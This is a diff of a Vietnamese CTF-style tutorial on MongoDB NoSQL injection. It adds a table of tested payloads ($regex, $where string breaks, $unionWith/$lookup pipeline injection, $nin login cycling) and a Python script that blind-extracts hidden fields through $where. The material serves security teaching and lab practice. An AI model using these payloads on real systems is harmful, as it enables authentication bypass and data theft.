@@ -6,7 +6,7 @@ NoSQL injection là họ hàng của SQL injection, nhưng xảy ra với các c
 
 ![Operator injection trong MongoDB](hinh-anh/operator-injection.svg)
 
-> **Môi trường đã chạy thử:** MongoDB 8.3, thư viện `mongodb` 7.10 và Mongoose 9.13 cho Node.js, Express 4.22 và 5.3. Mọi payload trong trang đều đã chạy, kể cả script dò dữ liệu ở cuối trang.
+> **Môi trường đã chạy thử:** MongoDB 8.3, thư viện `mongodb` 7.10 và Mongoose 9.13 cho Node.js, Express 4.22 và 5.3. Mọi payload trong trang đều đã chạy, kể cả hai script dò dữ liệu. Mục [Lấy flag](#lấy-flag) chạy trên một lab cất flag thật ở mật khẩu admin, trường ẩn, bản ghi ẩn và collection khác.
 
 ## Mục lục
 
@@ -223,10 +223,78 @@ Cách vượt `$ne` đã được kiểm thử trên một ứng dụng Express 
 
 ## Lấy flag
 
-- Flag thường là mật khẩu của admin hoặc nằm ở một trường riêng. Dùng `$regex` hay `$where` để đọc từng ký tự.
-- Không biết tên trường: dùng `Object.keys(this)` như mục [Tìm tên trường bị ẩn](#tìm-tên-trường-bị-ẩn).
-- Flag nằm ở tài khoản người khác: `$nin` để đăng nhập lần lượt từng người.
-- Hiện được sản phẩm bị ẩn bằng `'||1||'`: flag hay nằm trong mô tả của chính sản phẩm đó.
+Đăng nhập được bằng `{"$ne": null}` mới chỉ là vượt cửa. Flag thường nằm sâu hơn một chút: trong mật khẩu, trong một trường có tên lạ, trong bản ghi bị ẩn, hay ở một collection khác. Mọi payload dưới đây đã chạy trên Express 4.22, thư viện `mongodb` 7.10 và MongoDB 8.3, với flag thật cất ở đủ bốn chỗ đó.
+
+| Flag nằm ở | Bạn đang có | Payload | Kết quả thử |
+|---|---|---|---|
+| Mật khẩu của admin | Form đăng nhập nhận đối tượng | `{"username": "admin", "password": {"$regex": "^FLAG\\{"}}` | Đăng nhập thành công nghĩa là mật khẩu bắt đầu bằng `FLAG{`. Đọc trọn bằng [script $regex](#script-dò-dữ-liệu) |
+| Bản ghi bị ẩn | Tham số ghép chuỗi vào `$where` | `Gifts'\|\|1\|\|'` | Trả về cả sản phẩm ẩn, flag nằm trong mô tả của nó |
+| Bản ghi bị ẩn, chỉ lấy đúng nó | Như trên | `x'\|\|this.released==0\|\|'` | Chỉ trả về sản phẩm ẩn |
+| Collection khác | Pipeline của `aggregate()` | `[{"$unionWith": "secrets"}]` | Nối nguyên collection `secrets` vào kết quả |
+| Collection khác, gắn vào từng bản ghi | Như trên | `[{"$limit": 1}, {"$lookup": {"from": "secrets", "pipeline": [], "as": "s"}}]` | Bản ghi đầu tiên có thêm mảng `s` chứa toàn bộ `secrets` |
+| Trường có tên lạ | Body JSON được gộp nguyên vào truy vấn | Script bên dưới | Đọc ra tên mọi trường, rồi giá trị trường ẩn |
+
+Hai lưu ý từ lúc thử:
+
+- **Pipeline không liệt kê được collection.** Stage `$listClusterCatalog` báo lỗi `must run on a database, not a collection` khi chạy qua `collection.aggregate()`. Hãy đoán các tên quen: `flag`, `flags`, `secret`, `secrets`, `admin`, `config`, `users`.
+- **Ký tự `{` trong `$regex` nên escape**: viết `\\{` trong JSON (tức `\{` trong regex), vì `{` là ký tự đặc biệt của regex. Script `$regex` ở cuối trang tự làm việc này bằng `re.escape`.
+
+### Đọc trường có tên lạ bằng $where
+
+Khi server gộp nguyên body JSON vào truy vấn, bạn thêm được `$where` để hỏi MongoDB bất kỳ câu đúng/sai nào bằng JavaScript. Script dưới đây hỏi theo hai bước: đầu tiên đọc `Object.keys(this).join(',')` (danh sách tên trường của bản ghi admin), sau đó đọc giá trị của trường bạn chọn. Mỗi ký tự tốn khoảng 7 request:
+
+```python
+import sys
+import time
+import requests
+
+URL = sys.argv[1] if len(sys.argv) > 1 else "http://target/login"
+s = requests.Session()
+
+
+def dung(bieu_thuc):
+    """Hỏi MongoDB một câu đúng/sai bằng JavaScript trong $where."""
+    body = {"username": "admin", "$where": bieu_thuc}
+    r = s.post(URL, json=body, timeout=10)
+    time.sleep(0.2)                              # giữ nhịp vừa phải
+    return r.status_code == 200                  # đăng nhập thành công = đúng
+
+
+def lay(bieu_thuc, toi_da=300):
+    """Đọc giá trị chuỗi của một biểu thức JavaScript, từng ký tự một."""
+    ket_qua = ""
+    for i in range(toi_da):
+        thap, cao = 0, 127
+        while thap < cao:
+            giua = (thap + cao) // 2
+            if dung(f"String({bieu_thuc}).charCodeAt({i}) > {giua}"):
+                thap = giua + 1
+            else:
+                cao = giua
+        if thap == 0:                            # hết chuỗi: charCodeAt trả về NaN
+            break
+        ket_qua += chr(thap)
+        print("\r" + ket_qua, end="", flush=True)
+    print()
+    return ket_qua
+
+
+print("Các trường:", lay("Object.keys(this).join(',')"))
+truong = input("Đọc trường nào: ").strip()
+print("Giá trị:", lay("this." + truong))
+```
+
+Chạy: `python nosql_do.py http://target/login`. Kết quả thử, hết khoảng 1 phút 25 giây cho cả hai bước:
+
+```text
+Các trường: _id,username,password,bi_mat_9a
+Đọc trường nào: bi_mat_9a
+Giá trị: FLAG{p2h_mongo_truong_an}
+```
+
+So với cách dò từng tên trường bằng `match()` ở mục [Tìm tên trường bị ẩn](#tìm-tên-trường-bị-ẩn), cách này đọc cả danh sách trong một lượt và so sánh bằng mã ký tự nên không vướng ký tự đặc biệt của regex. Nếu server tắt JavaScript (`$where` báo lỗi), chuyển sang [$expr](#khi-javascript-bị-tắt-dùng-expr).
+
+Flag nằm ở tài khoản khác admin? Đăng nhập lần lượt từng người bằng `{"username": {"$nin": ["admin"]}, "password": {"$ne": null}}`. Mỗi lần server chào một người mới, thêm tên người đó vào danh sách `$nin` rồi gửi lại (đã thử: lần lượt ra `guest` rồi `admin` khi đổi danh sách).
 
 ## Script dò dữ liệu
 
